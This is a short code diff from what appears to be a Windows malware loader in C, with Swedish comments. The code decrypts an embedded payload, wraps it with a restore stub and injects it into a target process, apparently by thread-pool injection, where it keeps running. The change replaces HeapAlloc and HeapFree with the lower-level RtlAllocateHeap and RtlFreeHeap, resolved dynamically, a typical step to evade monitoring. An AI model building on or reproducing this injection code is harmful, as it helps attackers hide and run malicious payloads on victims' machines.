@@ -42,8 +42,8 @@ int wmain(VOID)
     hHeap = g_Api.pGetProcessHeap();
 
     // 4. Dekryptera payloaden ur .text till en lokal RW-buffer
-    pPlain = (PBYTE)g_Api.pHeapAlloc(hHeap, HEAP_ZERO_MEMORY, g_PayloadLen);
-    pWrapped = (PBYTE)g_Api.pHeapAlloc(hHeap, HEAP_ZERO_MEMORY,
+    pPlain = (PBYTE)g_Api.pRtlAllocateHeap(hHeap, HEAP_ZERO_MEMORY, g_PayloadLen);
+    pWrapped = (PBYTE)g_Api.pRtlAllocateHeap(hHeap, HEAP_ZERO_MEMORY,
         RESTORE_STUB_SIZE + g_PayloadLen + sizeof(ULONG_PTR));
     if (!pPlain || !pWrapped)
         goto _END;
@@ -79,9 +79,9 @@ int wmain(VOID)
 
 _END:
     if (pWrapped)
-        g_Api.pHeapFree(hHeap, 0, pWrapped);
+        g_Api.pRtlFreeHeap(hHeap, 0, pWrapped);
     if (pPlain)
-        g_Api.pHeapFree(hHeap, 0, pPlain);
+        g_Api.pRtlFreeHeap(hHeap, 0, pPlain);
     // Payloadregionen i target lämnas: payloaden fortsätter köra där.
     CloseTpInjectTarget(&Target);
     return iExit;
